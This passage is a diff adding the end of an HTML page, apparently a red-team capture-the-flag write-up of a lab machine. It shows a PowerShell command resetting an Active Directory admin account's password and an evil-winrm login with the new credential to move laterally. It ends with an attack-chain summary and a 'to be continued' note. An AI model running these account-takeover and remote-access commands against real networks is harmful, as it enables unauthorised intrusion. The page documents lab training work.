+Set-ADAccountPassword -Identity l.wilson_adm -NewPassword $npassw -Reset</code></pre>
+
+        <figure>
+          <img src="./imgs/reset-passw-of-lwilsonadm.png" alt="Resetting l.wilson_adm's password" />
+          <figcaption>Resetting <code>l.wilson_adm</code>'s password</figcaption>
+        </figure>
+
+        <h3>Lateral Movement to (l.wilson_adm)</h3>
+
+        <pre data-lang="bash"><code>evil-winrm -i $target -u 'l.wilson_adm' -p 'RedTeam@2026'</code></pre>
+
+        <figure>
+          <img src="./imgs/lateral-movemnt2.png" alt="WinRM shell as l.wilson_adm" />
+          <figcaption>WinRM shell as <code>l.wilson_adm</code></figcaption>
+        </figure>
+
+        <div class="highlight-box">
+          <strong>Current Attack Chain Status:</strong>
+          <code>j.arbuckle</code> -> <code>l.wilson</code> -> <code>l.wilson_adm</code>
+        </div>
+
+        <!-- ======================== TO BE CONTINUED ======================== -->
+        <div class="info-box">
+          (I will share the next part of this writeup next week)
+        </div>
+
+      <footer class="writeup-footer">
+        <a href="../../../#writeups" class="back-link">
+          <i class="fas fa-arrow-left" aria-hidden="true"></i> Back to Writeups
+        </a>
+        <div class="share-links">
+          <a href="#" aria-label="Share on LinkedIn" title="Share on LinkedIn">
+            <i class="fab fa-linkedin-in" aria-hidden="true"></i>
+          </a>
+          <a href="https://github.com/anxs3c/Garfield_Machine_Writeup" target="_blank" rel="noopener" aria-label="View on GitHub" title="View on GitHub">
+            <i class="fab fa-github" aria-hidden="true"></i>
+          </a>
+        </div>
+      </footer>
+    </div>
+  </main>
+
+  <footer class="footer">
+    <div class="container">
+      <div class="footer-grid">
+        <div>
+          <a href="../../../" class="footer-logo">ANXS<span>3C</span></a>
+          <p>Red Team Operator · Offensive Security</p>
+        </div>
+      </div>
+      <div class="footer-bottom">
+        <span>&copy; 2026 ANXS3C · All rights reserved</span>
+      </div>
+    </div>
+  </footer>
+
+  <button class="back-to-top" id="backToTop" aria-label="Back to top">
+    <i class="fas fa-arrow-up" aria-hidden="true"></i>
+  </button>
+
+  <script src="../../../js/main.js"></script>
+</body>
+</html>
